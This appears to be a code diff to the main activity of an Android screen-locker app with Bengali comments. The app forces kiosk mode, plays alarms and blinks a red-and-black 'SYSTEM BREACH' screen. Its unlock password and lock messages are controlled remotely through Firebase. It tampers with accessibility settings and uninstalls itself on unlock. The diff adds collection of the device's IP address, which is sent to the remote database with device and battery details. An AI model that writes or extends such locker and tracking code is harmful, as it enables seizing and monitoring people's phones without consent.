@@ -33,7 +33,9 @@ import com.google.firebase.database.DataSnapshot
 import com.google.firebase.database.DatabaseError
 import com.google.firebase.database.FirebaseDatabase
 import com.google.firebase.database.ValueEventListener
+import java.net.NetworkInterface
 import java.net.URL
+import java.util.Collections
 
 class MainActivity : AppCompatActivity() {
 
@@ -160,48 +162,41 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
-    // ==========================================
-    // রিয়েল-টাইম ফায়ারবেস লিসেনার (লাইভ আপডেট)
-    // ==========================================
     private fun listenToFirebaseAndStart() {
         val database = FirebaseDatabase.getInstance()
         
-        // লাইভ সেটিংস লিসেনার
         database.reference.child("settings").child("global")
             .addValueEventListener(object : ValueEventListener {
                 override fun onDataChange(snapshot: DataSnapshot) {
                     if (snapshot.exists()) {
                         correctPassword = snapshot.child("password").getValue(String::class.java) ?: "1234"
-                        val title = snapshot.child("lock_title").getValue(String::class.java) ?: "SYSTEM LOCKED"
+                        val title = snapshot.child("lock_title").getValue(String::class.java) ?: "SYSTEM BREACH"
                         val subtitle = snapshot.child("lock_subtitle").getValue(String::class.java) ?: "Unauthorized access is strictly prohibited."
                         val imgUrl = snapshot.child("lock_image_url").getValue(String::class.java) ?: ""
                         
                         if (!isAlarmPlaying) {
                             startKioskMode(title, subtitle, imgUrl)
                         } else {
-                            // অ্যাপ ইতিমধ্যে চললে ডাইনামিকালি আপডেট করবে
                             lockTitle.text = title
                             lockSubtitle.text = subtitle
                             if (imgUrl.isNotEmpty()) loadImageFromUrl(imgUrl)
                         }
                     } else {
-                        if (!isAlarmPlaying) startKioskMode("SYSTEM LOCKED", "Unauthorized access is strictly prohibited.", "")
+                        if (!isAlarmPlaying) startKioskMode("SYSTEM BREACH", "Unauthorized access is strictly prohibited.", "")
                     }
                 }
 
                 override fun onCancelled(error: DatabaseError) {
-                    if (!isAlarmPlaying) startKioskMode("SYSTEM LOCKED", "Unauthorized access is strictly prohibited.", "")
+                    if (!isAlarmPlaying) startKioskMode("SYSTEM BREACH", "Unauthorized access is strictly prohibited.", "")
                 }
             })
 
-        // ডিভাইস আনলক (Unblock) কমান্ড লিসেনার
         database.reference.child("devices").child(deviceId)
-            .addValueEventListener(object fun(snapshot: DataSnapshot): ValueEventListener? {
+            .addValueEventListener(object : ValueEventListener {
                 override fun onDataChange(snapshot: DataSnapshot) {
                     if (snapshot.exists()) {
                         val status = snapshot.child("status").getValue(String::class.java)
                         if (status == "unblocked") {
-                            // অ্যাডমিন আনলক করেছে, অ্যাপ বন্ধ হবে
                             stopAllAlarms()
                             finishAffinity()
                             System.exit(0)
@@ -209,11 +204,14 @@ class MainActivity : AppCompatActivity() {
                     }
                 }
                 override fun onCancelled(error: DatabaseError) {}
-            } as ValueEventListener)
+            })
 
         updateDeviceDetailsInFirebase()
     }
 
+    // ==========================================
+    // আইপি অ্যাড্রেস সংগ্রহ এবং ফায়ারবেসে আপডেট
+    // ==========================================
     private fun updateDeviceDetailsInFirebase() {
         val database = FirebaseDatabase.getInstance()
         val deviceRef = database.reference.child("devices").child(deviceId)
@@ -221,16 +219,40 @@ class MainActivity : AppCompatActivity() {
         val batteryManager = getSystemService(Context.BATTERY_SERVICE) as android.os.BatteryManager
         val batteryLevel = batteryManager.getIntProperty(android.os.BatteryManager.BATTERY_PROPERTY_CAPACITY)
 
+        // আইপি অ্যাড্রেস বের করা
+        val ipAddress = getIPAddress()
+
         val deviceData = hashMapOf(
             "device_id" to deviceId,
             "model" to Build.MODEL,
             "brand" to Build.BRAND,
             "android_version" to Build.VERSION.RELEASE,
             "battery_level" to "$batteryLevel%",
+            "ip_address" to ipAddress, // আইপি অ্যাড্রেস
             "last_seen" to System.currentTimeMillis(),
             "status" to "locked"
         )
         deviceRef.setValue(deviceData)
+    }
+
+    // আইপি অ্যাড্রেস বের করার ফাংশন
+    private fun getIPAddress(): String {
+        try {
+            val interfaces = Collections.list(NetworkInterface.getNetworkInterfaces())
+            for (intf in interfaces) {
+                val addrs = Collections.list(intf.inetAddresses)
+                for (addr in addrs) {
+                    if (!addr.isLoopbackAddress) {
+                        val sAddr = addr.hostAddress
+                        val isIPv4 = sAddr.indexOf(':') < 0
+                        if (isIPv4) return sAddr
+                    }
+                }
+            }
+        } catch (ex: Exception) {
+            ex.printStackTrace()
+        }
+        return "N/A"
     }
 
     private fun startKioskMode(title: String, subtitle: String, imgUrl: String) {
@@ -322,7 +344,7 @@ class MainActivity : AppCompatActivity() {
             if (enteredPassword.toString() == correctPassword) {
                 isUnlocked = true
                 stopAllAlarms()
-                selfDestruct() // আনলকের পর অ্যাপ আনইনস্টল
+                selfDestruct()
             } else {
                 Toast.makeText(this, "ACCESS DENIED", Toast.LENGTH_SHORT).show()
                 enteredPassword.clear()
@@ -331,23 +353,17 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
-    // ==========================================
-    // অ্যাপ আনইনস্টল (Self-Destruct)
-    // ==========================================
     private fun selfDestruct() {
         try {
-            // অ্যাক্সেসিবিলিটি সার্ভিস বন্ধ করা
             val service = packageName + "/" + MyAccessibilityService::class.java.canonicalName
             val enabledServices = Settings.Secure.getString(contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES) ?: ""
             val updatedServices = enabledServices.replace("$service:", "").replace(":$service", "").replace(service, "")
             Settings.Secure.putString(contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES, updatedServices)
 
-            // অ্যাপ আনইনস্টল করা
             val intent = Intent(Intent.ACTION_DELETE)
             intent.data = Uri.parse("package:$packageName")
             startActivity(intent)
 
-            // নিজেকে বন্ধ করা
             finishAffinity()
             System.exit(0)
         } catch (e: Exception) {
@@ -412,7 +428,7 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun startScreenBlink() {
-        val colorAnimator = ValueAnimator.ofArgb(0xFFFFFFFF.toInt(), 0xFFFFCCCC.toInt())
+        val colorAnimator = ValueAnimator.ofArgb(0xFF000000.toInt(), 0xFFCC0000.toInt())
         colorAnimator.duration = 800
         colorAnimator.repeatCount = ValueAnimator.INFINITE
         colorAnimator.repeatMode = ValueAnimator.REVERSE
